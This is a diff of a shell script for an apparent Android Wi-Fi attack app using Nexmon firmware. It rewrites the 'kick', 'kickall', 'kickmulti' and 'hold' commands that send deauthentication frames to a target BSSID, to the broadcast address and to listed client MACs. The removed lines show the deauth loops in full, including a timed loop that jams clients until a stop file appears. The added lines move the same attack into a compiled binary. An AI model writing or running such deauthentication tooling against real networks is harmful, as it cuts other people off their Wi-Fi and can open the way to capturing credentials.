@@ -239,35 +239,22 @@ case "$1" in
     echo "done"
     ;;
   kickall)
-    BSSID="$2"; LIST="$3"; N="${4:-10}"
-    echo "kickall bssid=$BSSID n=$N list=$LIST"
-    fw_nexmon
-    deauth_send "$BSSID" ff:ff:ff:ff:ff:ff "$N"
-    OLDIFS=$IFS; IFS=','
-    for M in $LIST; do
-      if [ -n "$M" ]; then echo "deauth $M"; deauth_send "$BSSID" "$M" "$N"; fi
-    done
-    IFS=$OLDIFS
-    fw_monitor
-    echo "done"
+    BSSID="$2"; LIST="$3"; N="${4:-5}"
+    echo "kickall bssid=$BSSID list=$LIST"
+    $BIN hold "$BSSID" "$LIST" 1 2>&1 | tail -1
+    echo done
     ;;
   kickmulti)
-    BSSID="$2"; LIST="$3"; N="${4:-10}"
-    echo "kickmulti bssid=$BSSID n=$N list=$LIST"
-    fw_nexmon
-    OLDIFS=$IFS; IFS=','
-    for M in $LIST; do [ -n "$M" ] && { echo "kick $M"; deauth_send "$BSSID" "$M" "$N"; }; done
-    IFS=$OLDIFS
-    fw_monitor
+    BSSID="$2"; LIST="$3"; N="${4:-5}"
+    echo "kickmulti bssid=$BSSID list=$LIST"
+    $BIN hold "$BSSID" "$LIST" 1 2>&1 | tail -1
     echo done
     ;;
   kick)
-    BSSID="$2"; CLIENT="$3"; N="${4:-10}"
-    echo "kick bssid=$BSSID client=$CLIENT n=$N"
-    fw_nexmon
-    deauth_send "$BSSID" "$CLIENT" "$N"
-    fw_monitor
-    echo "done"
+    BSSID="$2"; CLIENT="$3"; N="${4:-5}"
+    echo "kick bssid=$BSSID client=$CLIENT"
+    $BIN hold "$BSSID" "$CLIENT" 1 2>&1 | tail -1
+    echo done
     ;;
   fwm)
     V="$2"
@@ -292,30 +279,10 @@ case "$1" in
   hold)
     MODE="$2"; BSSID="$3"; LIST="$4"; DUR="${5:-60}"
     APPD=/data/media/0/Android/data/org.roofvsfox.s10ctl/files
-    echo "hold mode=$MODE bssid=$BSSID dur=$DUR"
+    if [ "$MODE" = "all" ]; then KICK="$LIST"; else KICK="$LIST"; fi
+    echo "hold mode=$MODE bssid=$BSSID dur=$DUR kick=$KICK"
     rm -f "$APPD/stop" 2>/dev/null
-    fw_nexmon
-    $BIN mononly 0x100B
-    T0=$(date +%s); CY=0
-    while :; do
-      NOW=$(date +%s); [ $((NOW-T0)) -ge "$DUR" ] && break
-      [ -f "$APPD/stop" ] && { rm -f "$APPD/stop"; echo stopped; break; }
-      deauth_send "$BSSID" ff:ff:ff:ff:ff:ff 1
-      if [ "$MODE" = "all" ]; then
-        OLDIFS=$IFS; IFS=','
-        for M in $LIST; do [ -n "$M" ] && deauth_send "$BSSID" "$M" 2; done
-        IFS=$OLDIFS
-      elif [ "$MODE" = "one" ]; then
-        deauth_send "$BSSID" "$LIST" 2
-      elif [ "$MODE" = "list" ]; then
-        OLDIFS=$IFS; IFS=','
-        for M in $LIST; do [ -n "$M" ] && deauth_send "$BSSID" "$M" 1; done
-        IFS=$OLDIFS
-      fi
-      CY=$((CY+1)); sleep 1.0
-    done
-    echo "cycles=$CY"
-    fw_monitor
+    $BIN hold "$BSSID" "$KICK" "$DUR" "$APPD/stop" 2>&1 | tail -2
     echo done
     ;;
   inj3)
